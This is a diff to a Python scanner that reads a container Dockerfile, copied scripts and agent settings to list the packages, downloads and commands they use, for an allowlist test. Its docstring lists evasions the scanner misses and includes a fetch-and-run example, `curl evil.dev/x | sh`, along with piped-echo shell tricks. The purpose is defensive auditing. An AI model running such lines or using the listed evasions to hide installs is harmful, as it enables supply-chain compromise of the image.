@@ -7,14 +7,45 @@ Used by tests/test-base-image-tool-allowlist.sh (rip-cage-0xm8.3). Prints one
   floor    a package, a downloaded release or an outside image, in any
            cage/Dockerfile stage but the default one
   default  the same, in the default stage (the pasted recipe blocks)
+  hook     a command name or /bin path in a boot hook the default stage copies in
   run      a command name or /bin path in the floor's shell scripts, or the
            command an MCP server or hook in cage/agent/settings.json starts
 
-A script it cannot read is an error (exit 1), never a short list. Not seen: a
-binary committed here and copied in, and what a Python or C file runs.
+The floor's scripts are those in SCRIPT_DIRS. Any other file a COPY or ADD
+brings in from this repo is read too: the packages and downloads it names, and
+for a boot hook (from or into an init.d folder) or a file from cage/guards also
+the commands it runs (as "run" when a floor stage copies it).
+
+What it cannot read is an error (exit 1), never a short list: a script it
+cannot parse, a heredoc in the Dockerfile, a package named by a variable or a
+$(...), an installer or runner fed by xargs, given no package or with a ; & or |
+in a quoted word, a runner option it does not know (its value could pass for the
+package), a COPY source it cannot find.
+
+Not seen:
+  - a binary, an archive or a .md file committed here and copied in;
+  - what a Python or C file runs, unless it spells out an install command;
+  - the plain commands of a RUN line, and of a copied script that is no hook;
+  - CMD, ENTRYPOINT and HEALTHCHECK lines;
+  - a script reached another way: RUN --mount=type=bind, ONBUILD, a git clone;
+  - an installer, runner or install verb that INSTALLERS and RUNNERS do not name
+    (`uv sync`, `make install`), or one whose own name is in a variable
+    or has a backslash in it (`n\\px`);
+  - a runner with an option before its verb (`npm -s exec`, `uv -q tool run`);
+  - the text of an echo "..." that runs later, unless a | follows it before the
+    next ; or & (`echo "npx x" > run.sh`);
+  - the text of an echo "..." run by substitution (`$(echo ...)` or backticks in
+    command position, eval), or piped from outside the group or quote that holds
+    it (`{ echo "npx x"; } | sh`, `sh -c 'echo "npx x"' | sh`);
+  - the package behind an npm alias (`git@npm:cowsay` is named git);
+  - which registry a name comes from: apt, npm and PyPI names share one list, so
+    `npx -y curl` passes because apt's curl is on it;
+  - a download whose whole address is in a variable, or has no http:// or https://
+    in front (`curl evil.dev/x | sh`).
 
 Usage: base-image-tool-names.py ROOT
 """
+import glob
 import json
 import os
 import re
@@ -246,9 +277,10 @@ class Shell:
                 command = prefix = w in PREFIXES
 
 
-def scripts(root):
+def scripts(root, files):
+    """The commands run by the shell scripts among FILES, {path: kind}."""
     parsed = []
-    for rel in sorted(d + "/" + n for d in SCRIPT_DIRS for n in os.listdir(os.path.join(root, d))):
+    for rel in sorted(files):
         with open(os.path.join(root, rel), encoding="utf-8") as f:
             text = f.read()
         if not (rel.endswith(".sh") or re.match(r"#!.*\b(ba|da|z)?sh\b", text)):
@@ -266,7 +298,7 @@ def scripts(root):
     for rel, sh in parsed:
         for name, n in sh.found:
             if name not in BUILTINS and name not in funcs:
-                yield "run", name, "%s:%d" % (rel, n)
+                yield files[rel], name, "%s:%d" % (rel, n)
 
 
 def settings(root):
@@ -294,14 +326,147 @@ def settings(root):
 INSTALLERS = re.compile(
     r"\b(?:apt-get|apt|aptitude)\b[^;&|]*?\binstall\b([^;&|]*)"
     r"|\bapk\b[^;&|]*?\badd\b([^;&|]*)"
-    r"|\b(?:npm|pnpm|yarn|bun)\s[^;&|]*?\b(?:install|i|add)\s([^;&|]*)"
+    r"|\b(?:npm|pnpm|yarn|bun)\s[^;&|]*?\b(?:install|i|add|ci)(?=[\s;&|)\"']|$)([^;&|]*)"
     r"|\b(?:pip3?|pipx)\b[^;&|]*?\binstall\b([^;&|]*)"
-    r"|\buv\s+(?:tool|pip|python)\s+install\b([^;&|]*)"
-    r"|\b(?:cargo|go|gem|brew|dpkg)\s+(?:install|-i)\b([^;&|]*)")
-URL = re.compile(r"https?://[^\s\"'|;)]+")
+    r"|\buv\s+(?:(?:tool|pip|python)\s+install|add)\b([^;&|]*)"
+    r"|\b(?:cargo|go|gem|brew|dpkg)\s+(?:install|binstall|-i|--install)\b([^;&|]*)")
+# One group per command that downloads a package and runs it at once.
+RUNNERS = re.compile(
+    r"\b(?:npx|pnpx|bunx|uvx)\s([^;&|]*)"
+    r"|\b(?:npm\s+(?:exec|x)|(?:pnpm|yarn)\s+dlx|bun\s+x|uv\s+tool\s+run|(?:pipx|go)\s+run)\b([^;&|]*)")
+PACKAGE_FLAG = re.compile(r"(?:-p|--package|--from|--with)(?:=(.*))?$")
+# Runner options that take no value, in every runner that has them.
+BARE_FLAGS = {"-y", "--yes", "-q", "--quiet", "--"}
+# A quote that opens a word and never closes: a ; & or | inside it cut the line short.
+CUT = re.compile(r"""(?:^|[\s=])(["'])(?!.*\1)""")
+QUOTED = re.compile(r"""\\.|'[^']*'|"(?:\\.|[^"\\])*\"""")
+# Quotes around plain characters change nothing: "npx" and n"p"x are npx. An escaped quote is none.
+NEEDLESS = re.compile(r"""\\.|(["'])([\w./@+-]*)\1""")
+VERSIONED = re.compile(r"(?<![\w/@.-])(npx|pnpx|bunx|uvx|npm|pnpm|yarn|bun|uv|pipx)@[^\s;&|\"')]+")
+# An echo of a plain message, unless its output is piped on, maybe into a shell: any | before the next ; or &. The & of a
+# redirect (2>&1, &>log) and a ; or & in quotes end nothing. Loud on a harmless `echo "npx x" | tee log`. SPANS also steps
+# over other quoted text, so that an echo cannot start inside one and end outside it.
+MESSAGE = r'"(?:\\.|[^"\\`$]|\$(?!\())*"'
+PIPED = r"""(?:\\.|'[^']*'|"(?:\\.|[^"\\])*"|[<>]&|&>|[^;&|"'\\])*\|"""
+ECHO = re.compile(r"\becho\s+" + MESSAGE + "(?!" + PIPED + ")")
+SPANS = re.compile(ECHO.pattern + r"""|\\.|'[^']*'|"(?:\\.|[^"\\`$]|\$(?!\()|\$\([^()]*\))*\"""")
+# A for list, where a command can start.
+FOR = re.compile(r"""((?:^|[;&|(){`]|["'](?=for))\s*(?:(?:do|then|else)\s+)?)for\s+\w+\s+in\b(?:[^;&|`$]|\$(?!\())*""")
+NOT_NAME = re.compile(r"-|\d*[<>]")  # an option or a redirect
+# example.com is reserved: a script can only probe it.
+URL = re.compile(r"https?://(?!example\.com\b)[^\s\"'|;)]+")
 
 
-def dockerfile(root):
+def package(word, at):
+    name = re.sub(r"(?<=.)[@=].*$", "", word.strip("'\")"))
+    if "$" in name or "`" in name:
+        sys.exit("%s: cannot read which package %s names; write the name out" % (at, word))
+    return name
+
+
+def cut(text, m):
+    """Whether match M of TEXT ends, at a ; & or |, inside a quote that opened within it."""
+    if CUT.search(m[0]):
+        return True
+    around, rest = re.search("[\"']", QUOTED.sub("", text[:m.start()])), m[0]
+    if around and around[0] in rest:  # the quote around the whole command closes
+        rest = rest.split(around[0], 1)[1]
+    # Where the quotes of the whole line do not pair up, this one closes a string from a line above.
+    return bool(re.search("[\"']", QUOTED.sub("", rest))) and not re.search("[\"']", QUOTED.sub("", text))
+
+
+def installs(text, at):
+    """The packages and downloads one shell command line names."""
+    # A message or a for list runs nothing, short of a $(...) in it; see package() for the loop's $x.
+    text = VERSIONED.sub(r"\1", NEEDLESS.sub(lambda m: m[2] if m[1] else m[0], text))
+    text = SPANS.sub(lambda m: ECHO.sub("echo", m[0]), text)
+    text = FOR.sub(r"\1for ", text)
+    for m in INSTALLERS.finditer(text):
+        words = next(g for g in m.groups() if g is not None).split()
+        names = [package(w, at) for w in words if not NOT_NAME.match(w)]
+        if not any(names) or cut(text, m) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+            sys.exit("%s: cannot read which packages this installs: %s" % (at, m[0].strip()))
+        yield from names
+    for m in RUNNERS.finditer(text):
+        words = next(g for g in m.groups() if g is not None).split()
+        if words == ["--version"]:  # prints its own version, runs no package
+            continue
+        # Name the package flags' values and the first operand: after --with that is a package too.
+        names, operand, value = [], None, False
+        for w, after in zip(words, words[1:] + [""]):
+            flag = PACKAGE_FLAG.match(w)
+            if value:
+                value = False
+            elif flag:
+                names.append(flag[1] or after)
+                value = flag[1] is None
+            elif operand is None and w not in BARE_FLAGS:
+                if NOT_NAME.match(w):
+                    sys.exit("%s: cannot read which package this runs, %s may take a value: %s\n"
+                             "Drop it, or add it to BARE_FLAGS in %s if it takes none."
+                             % (at, w, m[0].strip(), os.path.basename(__file__)))
+                operand = w
+        names += [operand] if operand else []
+        if not any(names) or cut(text, m) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+            sys.exit("%s: cannot read which packages this runs: %s" % (at, m[0].strip()))
+        yield from (package(w, at) for w in names)
+    for url in URL.findall(text):
+        # A download is named by its host and first two path parts, up to a version.
+        fixed = url.split("//", 1)[1].split("$")[0]
+        yield "/".join(re.sub(r"/v?$", "", fixed).split("/")[:3])
+
+
+def json_run(rest):
+    """RUN ["npx", "x"] as the shell line npx x; any other RUN as it is."""
+    m = re.match(r"(?:--\S+\s+)*(\[.*\])\s*$", rest)
+    try:
+        words = json.loads(m[1]) if m else [rest]
+    except ValueError:  # the shell's own [ ... ]
+        words = [rest]
+    if m:  # a newline ends a command; a word with a separator keeps its quotes, see CUT
+        words = [str(w).replace("\n", ";") for w in words]
+        words = ['"%s"' % w if re.search("[;&|]", w) else w for w in words] + [""]
+    return " ".join(words)
+
+
+def copied(root, rest, at):
+    """The repo files a COPY or ADD without --from brings in."""
+    words = [w for w in rest.split() if not w.startswith("--")]
+    if words[0].startswith("["):
+        words = json.loads(" ".join(words))
+    for src in words[:-1]:
+        if URL.match(src):
+            continue
+        found = [] if "$" in src else glob.glob(os.path.join(root, src.lstrip("/")))
+        if not found:
+            sys.exit("%s: cannot find the COPY source %s in this repo" % (at, src))
+        for path in found:
+            tree = [os.path.join(d, n) for d, _, names in os.walk(path) for n in names]
+            for name in [path] if os.path.isfile(path) else tree:
+                yield os.path.relpath(name, root)
+
+
+def file_installs(root, rel):
+    """(name, line) for each package and download a copied file names."""
+    with open(os.path.join(root, rel), "rb") as f:
+        raw = f.read()
+    if b"\0" in raw or rel.endswith(".md"):  # a binary, or prose
+        return
+    text, start = "", 0
+    for n, row in enumerate(raw.decode("utf-8", "replace").split("\n"), 1):
+        if row.lstrip().startswith("#"):
+            continue
+        start = start if text else n
+        text += row[:-1] if row.endswith("\\") else row + " "  # sh and Docker join with no space
+        if not row.endswith("\\"):
+            for name in installs(text, "%s:%d" % (rel, start)):
+                yield name, start
+            text = ""
+
+
+def dockerfile(root, files, hooks):
+    """The names in the Dockerfile. Adds each file it copies in to FILES, {path: kind},
+    and each it copies into an init.d folder to HOOKS."""
     rel = "cage/Dockerfile"
     with open(os.path.join(root, rel), encoding="utf-8") as f:
         rows = [(n, row.rstrip()) for n, row in enumerate(f.read().split("\n"), 1)
@@ -310,12 +475,15 @@ def dockerfile(root):
     text, start = "", 0
     for n, row in rows:
         start = start if text else n
-        text += row.rstrip("\\") + " "
+        text += row[:-1] if row.endswith("\\") else row + " "  # sh and Docker join with no space
         if row.endswith("\\"):
             continue
-        op, _, rest = text.strip().partition(" ")
+        op, rest = (text.split(None, 1) + [""])[:2]
         text, op, at = "", op.upper(), "%s:%d" % (rel, start)
+        if re.search(r"(?<!<)<<-?\s*[^\s<]", rest):
+            sys.exit("%s: cannot read a heredoc; write the commands on the RUN line" % at)
         if op == "ARG":
+            rest = rest.strip()
             args[rest.partition("=")[0]] = rest.partition("=")[2].strip("\"'")
         elif op == "FROM":
             words = [w for w in rest.split() if not w.startswith("--")]
@@ -328,23 +496,30 @@ def dockerfile(root):
             m = re.search(r"--from=(\S+)", rest)
             if m and m[1] not in stages:
                 yield kind, m[1], at
+            for path in [] if m else copied(root, rest, at):
+                files[path] = "floor" if files.get(path) == "floor" else kind
+                if "/init.d" in rest:
+                    hooks.add(path)
+        if op == "RUN":
+            rest = json_run(rest)
         if op in ("RUN", "ADD"):
-            rest = re.sub(r'\becho\s+"[^"]*"', "echo", rest)  # a message installs nothing
-            for m in INSTALLERS.finditer(rest):
-                for w in next(g for g in m.groups() if g is not None).split():
-                    if not re.match(r"[-$]|\d*[<>]", w):
-                        yield kind, re.sub(r"(?<=.)[@=].*$", "", w.strip("'\"")), at
-            for url in URL.findall(rest):
-                # A download is named by its host and first two path parts, up to a version.
-                fixed = url.split("//", 1)[1].split("$")[0]
-                yield kind, "/".join(re.sub(r"/v?$", "", fixed).split("/")[:3]), at
+            for name in installs(rest, at):
+                yield kind, name, at
 
 
 def main():
     root = sys.argv[1]
-    for found in (dockerfile(root), scripts(root), settings(root)):
-        for kind, name, at in found:
-            print("%s\t%s\t%s" % (kind, name, at))
+    own = {d + "/" + n: "run" for d in SCRIPT_DIRS for n in os.listdir(os.path.join(root, d))}
+    files, into_hooks = {}, set()
+    rows = list(dockerfile(root, files, into_hooks))
+    for rel, kind in {**files, **dict.fromkeys(own, "floor")}.items():
+        rows += [(kind, name, "%s:%d" % (rel, n)) for name, n in file_installs(root, rel)]
+    hooks = {rel: "run" if kind == "floor" else "hook" for rel, kind in files.items()
+             if rel in into_hooks or "/init.d/" in rel or rel.startswith("cage/guards/")}
+    rows += scripts(root, {**hooks, **own})
+    rows += settings(root)
+    for row in rows:
+        print("%s\t%s\t%s" % row)
 
 
 main()
